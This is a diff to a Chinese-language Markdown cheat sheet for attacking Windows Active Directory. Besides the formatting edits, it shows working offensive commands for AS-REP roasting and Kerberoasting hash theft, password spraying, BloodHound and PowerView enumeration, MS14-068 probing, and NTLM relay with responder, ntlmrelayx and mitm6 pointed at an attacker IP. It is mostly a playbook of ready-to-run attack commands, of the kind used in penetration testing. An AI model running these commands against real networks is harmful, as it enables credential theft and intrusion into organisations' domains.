@@ -35,7 +35,7 @@ cme smb <dc-ip> -u user.txt -p password.txt # 交叉爆破，根据密码策略�
 
 #### ASREP-Roasting攻击
 
-##### 获取hash
+#### 获取hash
 
 ```
 python GetNPUsers.py <domain>/ -usersfile <usernames.txt> -format hashcat -outputfile <hashes.domain.txt>
@@ -43,7 +43,7 @@ python GetNPUsers.py <domain>/ -usersfile <usernames.txt> -format hashcat -outpu
 Rubeus asreproast /format:hashcat
 ```
 
-##### 获取ASREP-Roastable账号
+#### 获取ASREP-Roastable账号
 
 ```
 Get-DomainUser -PreauthNotRequired -Properties SamAccountName
@@ -55,29 +55,27 @@ MATCH (u:User {dontreqpreauth:true}), (c:Computer), p=shortestPath((u)-[*1..]->(
 
 #### 获取其他账户密码
 
-##### 1.获取域内所有账户名
+#### 获取域内所有账户名
 
 ```
 GetADUsers.py -all -dc-ip <dc_ip> <domain>/<username>
 ```
 
-##### 2.枚举 SMB 共享
+#### 枚举 SMB 共享
 
 ```
 cme smb <ip> -u <user> -p <password> --shares
 ```
 
-##### 3.bloodhound
+#### bloodhound
 
 ```
 bloodhound-python -d <domain> -u <user> -p <password> -gc <dc> -c all
 ```
 
-##### 4.powerview / pywerview
-
 #### Kerberoasting攻击
 
-##### 获取hash
+#### 获取hash
 
 ```
 GetUserSPNs.py -request -dc-ip <dc_ip> <domain>/<user>:<password>
@@ -85,7 +83,7 @@ GetUserSPNs.py -request -dc-ip <dc_ip> <domain>/<user>:<password>
 Rubeus kerberoast
 ```
 
-##### 查找 kerberoastable 账号
+#### 查找 kerberoastable 账号
 
 ```
 Get-DomainUser -SPN -Properties SamAccountName, ServicePrincipalName
@@ -97,7 +95,7 @@ MATCH (u:User {hasspn:true}), (c:Computer), p=shortestPath((u)-[*1..]->(c)) RETU
 
 #### MS14-068
 
-FindSMB2UPTime.py <ip>
+运行 `FindSMB2UPTime.py` 探测目标补丁（参数为 `<ip>`）：
 
 ```
 rpcclient $> lookupnames <name>
@@ -168,7 +166,7 @@ responder -I eth0 # 记得先关闭本机的 smb 和 http 服务
 ntlmrelayx.py -tf targets.txt
 ```
 
-#### mitm6 -i eth0 -d <domain>
+#### mitm6 -i eth0 -d
 
 ```
 ntlmrelayx.py -6 -wh <attacker_ip> -l /tmp -socks -debug
